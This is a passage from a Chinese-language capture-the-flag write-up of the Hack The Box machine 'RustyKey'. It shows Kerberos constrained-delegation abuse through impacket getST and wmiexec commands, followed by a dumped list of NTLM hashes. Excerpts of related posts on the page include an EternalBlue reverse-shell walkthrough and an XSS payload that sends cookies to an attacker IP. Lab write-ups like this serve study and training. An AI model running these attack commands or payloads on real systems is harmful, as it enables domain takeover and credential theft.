+<p>backupadmin用户属于ENTERPRISE ADMINS组，并且可以直接提权dc，然后可以看到mm用户是隶属于DELEGATIONMANAGER组，并且DELEGATIONMANAGER组对dc有AddAllowedToAct属性</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/ldrBOU4IapPsoXv.png" alt="image-20260203233811239"></p>
+<p>因为之前已经允许it3主机ker约束委托，然后利用 it3 计算机账户的 kerbr约束委托权限，通过 s4u2roxy 机制模拟 backupadmin 用户，获取对域控制器 dc上 CIFS 服务的服务票据（tgs）</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">impacket-getST -spn &#x27;cifs/dc.rustykey.htb&#x27; -impersonate backupadmin -dc-ip 10.10.11.75 &#x27;rustykey.htb/IT-COMPUTER3$:Rusty88!&#x27;``export KRB5CCNAME=backupadmin@cifs_dc.rustykey.htb@RUSTYKEY.HTB.ccache``impacket-wmiexec -k -no-pass &#x27;rustykey.htb/backupadmin@dc.rustykey.htb&#x27;</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/kXOnVwW6geNH4mE.png" alt="image-20260203233833594"></p>
+<p>成功的拿到了root flag</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/02/03/9b3Z2o7jy1UeXMf.png" alt="image-20260203233845786"></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Administrator:500:aad3b435b51404eeaad3b435b51404ee:f7a351e12f70cc177a1d5bd11b28ac26:::Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::krbtgt:502:aad3b435b51404eeaad3b435b51404ee:f4ad30fa8d8f2cfa198edd4301e5b0f3:::rr.parker:1137:aad3b435b51404eeaad3b435b51404ee:d0c72d839ef72c7d7a2dae53f7948787:::mm.turner:1138:aad3b435b51404eeaad3b435b51404ee:7a35add369462886f2b1f380ccec8bca:::bb.morgan:1139:aad3b435b51404eeaad3b435b51404ee:44c72edbf1d64dc2ec4d6d8bc24160fc:::gg.anderson:1140:aad3b435b51404eeaad3b435b51404ee:93290d859744f8d07db06d5c7d1d4e41:::dd.ali:1143:aad3b435b51404eeaad3b435b51404ee:20e03a55dcf0947c174241c0074e972e:::ee.reed:1145:aad3b435b51404eeaad3b435b51404ee:2b576acbe6bcfda7294d6bd18041b8fe:::nn.marcos:1146:aad3b435b51404eeaad3b435b51404ee:33aa36a7ec02db5f2ec5917ee544c3fa:::backupadmin:3601:aad3b435b51404eeaad3b435b51404ee:34ed39bc39d86932b1576f23e66e3451:::DC$:1000:aad3b435b51404eeaad3b435b51404ee:b266231227e43be890e63468ab168790:::Support-Computer1$:1103:aad3b435b51404eeaad3b435b51404ee:5014a29553f70626eb1d1d3bff3b79e2:::Support-Computer2$:1104:aad3b435b51404eeaad3b435b51404ee:613ce90991aaeb5187ea198c629bbf32:::Support-Computer3$:1105:aad3b435b51404eeaad3b435b51404ee:43c00d56ff9545109c016bbfcbd32bee:::Support-Computer4$:1106:aad3b435b51404eeaad3b435b51404ee:c52b0a68cb4e24e088164e2e5cf2b98a:::Support-Computer5$:1107:aad3b435b51404eeaad3b435b51404ee:2f312c564ecde3769f981c5d5b32790a:::Finance-Computer1$:1118:aad3b435b51404eeaad3b435b51404ee:d6a32714fa6c8b5e3ec89d4002adb495:::Finance-Computer2$:1119:aad3b435b51404eeaad3b435b51404ee:49c0d9e13319c1cb199bc274ee14b04c:::Finance-Computer3$:1120:aad3b435b51404eeaad3b435b51404ee:65f129254bea10ac4be71e453f6cabca:::Finance-Computer4$:1121:aad3b435b51404eeaad3b435b51404ee:ace1db31d6aeb97059bf3efb410df72f:::Finance-Computer5$:1122:aad3b435b51404eeaad3b435b51404ee:b53f4333805f80406b4513e60ef83457:::IT-Computer1$:1123:aad3b435b51404eeaad3b435b51404ee:fe60afe8d9826130f0e06cd2958a8a61:::IT-Computer2$:1124:aad3b435b51404eeaad3b435b51404ee:73d844e19c8df244c812d4be1ebcff80:::IT-Computer3$:1125:aad3b435b51404eeaad3b435b51404ee:b52b582f02f8c0cd6320cd5eab36d9c6:::IT-Computer4$:1126:aad3b435b51404eeaad3b435b51404ee:763f9ea340ccd5571c1ffabf88cac686:::IT-Computer5$:1127:aad3b435b51404eeaad3b435b51404ee:1679431d1c52638688b4f1321da14045:::</span><br></pre></td></tr></table></figure></article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://benbenbendang.github.io">Benben Dan</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://benbenbendang.github.io/2026/01/03/HTB-Rustykey-WP/">https://benbenbendang.github.io/2026/01/03/HTB-Rustykey-WP/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://benbenbendang.github.io" target="_blank">BenD</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/HTB/">HTB</a></div><div class="post-share"><div class="social-share" data-image="/img/bj/16.webp" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related" href="/2026/01/20/%E4%B8%80%E9%94%AE%E6%89%BE%E5%9B%9EQQ%E7%A9%BA%E9%97%B4%E7%9A%84%E6%89%80%E6%9C%89%E5%8A%A8%E6%80%81/" title="一键找回QQ空间的所有动态"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/21.webp" onerror="onerror=null;src='/img/404.jpg'" alt="cover of previous post"><div class="info"><div class="info-1"><div class="info-item-1">上一篇</div><div class="info-item-2">一键找回QQ空间的所有动态</div></div><div class="info-2"><div class="info-item-1"> 能看到很多一起东西，希望别勾起你们的回忆 1下载地址:https://wwvs.lanzoue.com/iQD962exqsed  </div></div></div></a><a class="pagination-related" href="/2026/01/02/MSF%E8%8E%B7%E5%8F%96Windows%E7%9A%84shell%E5%90%8E/" title="MSF获取Windows的shell后"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/41.webp" onerror="onerror=null;src='/img/404.jpg'" alt="cover of next post"><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">MSF获取Windows的shell后</div></div><div class="info-2"><div class="info-item-1">扫描器的使用use auxiliary&#x2F;scanner&#x2F;smb&#x2F;smb_ms17_010 攻击模块的使用下一步操作：发起攻击 (Exploit) 既然扫描器已经告诉你目标是“易受攻击”的，你现在的动作应该是从 辅助模块（Scanner） 切换到 攻击模块（Exploit）。 请按照以下顺序输入命令：  切换模块： Bash 1use exploit/windows/smb/ms17_010_eternalblue  设置目标 IP： Bash 1set RHOSTS 192.168.20.135  设置攻击载荷（通常默认就是这个，但建议检查一下）： Bash 1set PAYLOAD windows/x64/meterpreter/reverse_tcp  设置你自己的 IP（Kali 的 IP，用于接收反弹回来的 Shell）： Bash 12# 先在另一个终端用 ip addr 确认你的网卡 IPset LHOST [你的Kali的IP]  开火攻击： Bash 1exploit  进入Windows之后的操作 1. 基础环境与权限感知在任何操作...</div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/2024/08/20/HTB-SolarLab-WP/" title="HTB-SolarLab-WP"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/26.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2024-08-20</div><div class="info-item-2">HTB-SolarLab-WP</div></div><div class="info-2"><div class="info-item-1">现在hosts中添加  然后使用nmap进行扫描  开了smb服务和http,访问网页  一个倒计时网页,没啥用 回头看看smb服务能不能免密访问  可以空密码登录,并且有两个共享文件夹,查看文件夹内容  发现有几个文件夹,还有表格,先下载下来  发现了账号和密码,先记下来,在对网页进行信息收集  没有多余的网页,也没后台,感觉有问题,重新扫描端口,看看是不是藏了大端口,我最开始的nmap扫描只能扫描常见端口  猜想是对的,确实藏了一个端口(因为最开始我们在表格中获取到了passwd,肯定可以用得到),访问的时候会显示出错,需要把这个也加进hosts中  发现登录页面  结合最开始的那个表格,进行爆破,即可爆破出账号和密码  发现三个长度不一样的,尝试登录看看  第三个可以登录      试了一下全部报错沟八用没有,看样子只能找漏洞了  有洞!!!!! 这个漏洞的大概意思就是可以将html的代码自动识别到系统的python中进行运行,从而获得RCE,下面进行具体操作  shell编写    获得权限 获得user  下面肯定就是提权了,查看端口,发现开了两个端口,但是我们现在没办...</div></div></div></a><a class="pagination-related" href="/2024/08/20/HTB-Mailing-WP/" title="HTB-Mailing-WP"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/52.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2024-08-20</div><div class="info-item-2">HTB-Mailing-WP</div></div><div class="info-2"><div class="info-item-1"> 拿到ip先端口扫描  然后再hosts里面加上网址  打开网页查看   对网站进行信息收集,发现参数  是一个下载的参数,看看能不能找到漏洞,抓包测试  发现目录遍历漏洞,信息收集后发现这个网站是一个hmailserver的邮件系统,直接去网上找一下这个服务的安装说明和安装的配置文件位置   找到密码,找一个网站解一下md5 https://hashes.com/zh/decrypt/hash  得到账号和密码后直接登录telent发现什么都没有  信息收集找漏洞,发现有一个RCE漏洞  github:https://github.com/xaitax/CVE-2024-21413-Microsoft-Outlook-Remote-Code-Execution-Vulnerability 大概意思就是发送一个虚拟的文件,这个虚拟的文件可以获取到Windows的NTML(Windows的密码加密方式)  python3 CVE-2024-21413.py –server mailing.htb –port 587 –username administrator@mailing.h...</div></div></div></a><a class="pagination-related" href="/2026/01/23/HTB-Imagery-WP/" title="HTB-Imagery-WP"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/31.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-01-23</div><div class="info-item-2">HTB-Imagery-WP</div></div><div class="info-2"><div class="info-item-1">HTB-Imagery扫描靶机 1nmap -A -v 10.10.11.88   就两个端口，有个8000端口可以访问，把imagery.htb放到host然后访问一下  进入后可以看到右上角个注册和登录按钮，先注册然后登陆进去   有个upload按钮，可以上传图片格式的文件，先尝试上传图片  在自己的图库里面可以看到刚刚上传的图片，并且可以下载删除，但是不能传送和修改图片，估计需要admin账号，查看一下登陆框有没有xss漏洞  看来啥也没有，看一下页面，可以发现最底下有个有个Report bug的按钮  这个是用来报告图库的bug使用  测试一下有没有xss漏洞，用bp抓包，可以看到有返回请求，不断的发请求  利用xss漏洞拿到admin的cookie 1&lt;img src=1 onerror=&quot;document.location=&#x27;http://10.10.14.24/cxk/&#x27;+ document.cookie&quot;&gt;&lt;/img&gt;  成功的拿到了admin的cookie，然后将cookie写到后台，更新重新打开...</div></div></div></a><a class="pagination-related" href="/2024/09/23/HTB-Usage-WP/" title="HTB-Usage-WP"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/21.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2024-09-23</div><div class="info-item-2">HTB-Usage-WP</div></div><div class="info-2"><div class="info-item-1">先添加hosts  然后访问网页  目录扫描得到 admin.usage.htb子域名 在hosts中添加,然后查看  弱密码进不去,重新找洞, 可以根据框架寻找漏洞   注册账号看看  没事用,就是博客 漏洞暂时不知道版本,先不测试,继续找找输入框,看看有没有sql漏洞 忘记密码地方可以输入邮箱,测试发现有小问题,直接拉到sqlmap中跑  拉到本地,级别调最高进行测试  成功扫到库.进入博客库中查看admin密码  复制出来使用john爆破或者是hashcat爆破  hashid 查看加密方式  在hashcat中找到对应的代码  获取到正确密码  登录admin用户  没有如何有用信息,发现头像可以换,直接上传木马  编写木马  测试   但是有一个问题,马好像只能存在一分钟(甚至更短)所以上传成功后立马写shell弹到权限  尽量使用python吧   利用python升级成交互式shell   root.txt在网站根目录下 大致思路是 先能登录dash用户 然后想办法登录另外一个用户(因为另外一个用户sudo中可以运行一个脚本) 然后想办法登录root 目前我们通过s...</div></div></div></a><a class="pagination-related" href="/2024/08/19/HTB-MagicGardens-WP-%E9%83%A8%E5%88%86/" title="HTB-MagicGardens-WP(部分)"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/58.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2024-08-19</div><div class="info-item-2">HTB-MagicGardens-WP(部分)</div></div><div class="info-2"><div class="info-item-1">使用nmap对ip扫描发现域名,放进hosts中去访问80,还有5000存在docker   打开网站发现是一个卖花的  没什么可用信息,扫一下网站目录  有一个admin,访问查看  存在一个注册页面,查了一下有这个cms,但是具体版本没办法找到,所以先放一放 注册一个账号登录网页看看有没有信息,因为这是个卖花的,所以买一朵花看看  大概意思就是购买成功了,出示二维码可以折扣,我们找一下二维码  找了半天,发现在右上角  进入之后发现有三种卡可以升级  但是我升级的时候发现三张卡是不同的域名,鼠标悬停就可以显示  抓包看一下参数  bank是显示域名,将bank改成本地的IP地址,再用python搭建一个局域网看看有没有访问记录  有回显但是501报错了,用别的方法试一下api  没找到这个域名,那就把这个加进hosts中   这个报错是405,说明请求方式不对,那就改成POST请求  请求方式对了,但是缺少参数,或者是格式有问题,再进行修改,将POST参数加进去  把参数加进去之后回显了402报错,具体报错信息我查了,感觉  到这里我没思路了,大概就是需要触发条件,借鉴了一下...</div></div></div></a></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/butterfly-icon.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">Benben Dan</div><div class="author-info-description"></div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">35</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">37</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">4</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/benbenbendang"><i class="fab fa-github"></i><span>Follow Me</span></a><div class="card-info-social-icons"><a class="social-icon" href="https://github.com/benbenbendang" target="_blank" title="Github"><i class="fab fa-github" style="color: #24292e;"></i></a></div></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">愿诸位道友心境四季如春❤</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#HTB-Rustykey"><span class="toc-number">1.</span> <span class="toc-text">HTB-Rustykey</span></a></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item"><a class="thumbnail" href="/2026/10/24/vulnhub-wintermute-1/" title="VulnHub靶机渗透 - WinterMute-1"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/09.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="VulnHub靶机渗透 - WinterMute-1"/></a><div class="content"><a class="title" href="/2026/10/24/vulnhub-wintermute-1/" title="VulnHub靶机渗透 - WinterMute-1">VulnHub靶机渗透 - WinterMute-1</a><time datetime="2026-10-24T09:50:00.000Z" title="发表于 2026-10-24 17:50:00">2026-10-24</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/10/24/vulnhub-powergrid-1-0-1/" title="VulnHub靶机渗透 - PowerGrid 1.0.1"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/06.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="VulnHub靶机渗透 - PowerGrid 1.0.1"/></a><div class="content"><a class="title" href="/2026/10/24/vulnhub-powergrid-1-0-1/" title="VulnHub靶机渗透 - PowerGrid 1.0.1">VulnHub靶机渗透 - PowerGrid 1.0.1</a><time datetime="2026-10-24T09:41:00.000Z" title="发表于 2026-10-24 17:41:00">2026-10-24</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/09/14/%E5%8F%A4%E6%B3%95CTF%E6%89%8B%E8%89%BA%E4%BA%BA/" title="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/36.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值"/></a><div class="content"><a class="title" href="/2026/09/14/%E5%8F%A4%E6%B3%95CTF%E6%89%8B%E8%89%BA%E4%BA%BA/" title="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值">古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值</a><time datetime="2026-09-14T03:15:00.000Z" title="发表于 2026-09-14 11:15:00">2026-09-14</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/09/02/%E6%BC%8F%E6%B4%9E%E6%8C%96%E6%8E%98%E5%BF%83%E5%BE%97/" title="漏洞挖掘心得：从资产收集到报告提交"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/51.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="漏洞挖掘心得：从资产收集到报告提交"/></a><div class="content"><a class="title" href="/2026/09/02/%E6%BC%8F%E6%B4%9E%E6%8C%96%E6%8E%98%E5%BF%83%E5%BE%97/" title="漏洞挖掘心得：从资产收集到报告提交">漏洞挖掘心得：从资产收集到报告提交</a><time datetime="2026-09-02T01:00:00.000Z" title="发表于 2026-09-02 09:00:00">2026-09-02</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/08/03/ENScan%20Aurora%20GUI%E5%9B%BE%E5%BD%A2%E5%8C%96/" title="ENScan Aurora GUI图形化"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/21.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="ENScan Aurora GUI图形化"/></a><div class="content"><a class="title" href="/2026/08/03/ENScan%20Aurora%20GUI%E5%9B%BE%E5%BD%A2%E5%8C%96/" title="ENScan Aurora GUI图形化">ENScan Aurora GUI图形化</a><time datetime="2026-08-03T00:53:33.000Z" title="发表于 2026-08-03 08:53:33">2026-08-03</time></div></div></div></div></div></div></main><footer id="footer" style="background-image: url(/img/wallhaven-k881zd_2560x160.webp);"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2023 - 2026 By Benben Dan</span></div><div class="footer_custom_text">Hi!欢迎来到我的博客网站</div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.5.3"></script><script src="/js/main.js?v=5.5.3"></script><script src="https://cdn.jsdelivr.net/npm/vanilla-lazyload@19.1.3/dist/lazyload.iife.min.js"></script><script src="/js/snackbar.min.js"></script><div class="js-pjax"></div><div id="aplayer-fixed"></div><script src="/js/local-music.js?v=20260826-manual-play"></script><script defer="defer" id="fluttering_ribbon" mobile="true" src="/js/canvas-fluttering-ribbon.min.js"></script><script id="click-heart" src="/js/click-heart.min.js" async="async" mobile="false"></script><script src="/js/pjax.min.js" defer="defer"></script><script>document.addEventListener('DOMContentLoaded', () => {
+  const pjaxSelectors = ["head > title","#config-diff","#body-wrap","#rightside-config-hide","#rightside-config-show",".js-pjax"]
+
+  window.pjax = new Pjax({
+    elements: 'a:not([target="_blank"])',
+    selectors: pjaxSelectors,
+    cacheBust: false,
+    analytics: false,
+    scrollRestoration: false
+  })
+
+  const triggerPjaxFn = (val) => {
+    if (!val) return
+    Object.values(val).forEach(fn => {
+      try {
+        fn()
+      } catch (err) {
+        console.debug('Pjax callback failed:', err)
+      }
+    })
+  }
+
+  document.addEventListener('pjax:send', () => {
+    // removeEventListener
+    btf.removeGlobalFnEvent('pjaxSendOnce')
+    btf.removeGlobalFnEvent('themeChange')
+
+    // reset readmode
+    const $bodyClassList = document.body.classList
+    if ($bodyClassList.contains('read-mode')) $bodyClassList.remove('read-mode')
+
+    triggerPjaxFn(window.globalFn.pjaxSend)
+  })
+
+  document.addEventListener('pjax:complete', () => {
+    btf.removeGlobalFnEvent('pjaxCompleteOnce')
+    document.querySelectorAll('script[data-pjax]').forEach(item => {
+      const newScript = document.createElement('script')
+      const content = item.text || item.textContent || item.innerHTML || ""
+      Array.from(item.attributes).forEach(attr => newScript.setAttribute(attr.name, attr.value))
+      newScript.appendChild(document.createTextNode(content))
+      item.parentNode.replaceChild(newScript, item)
+    })
+
+    triggerPjaxFn(window.globalFn.pjaxComplete)
+  })
+
+  document.addEventListener('pjax:error', e => {
+    if (e.request.status === 404) {
+      false
+        ? pjax.loadUrl('/404.html')
+        : window.location.href = e.request.responseURL
+    }
+  })
+})</script></div></body></html>
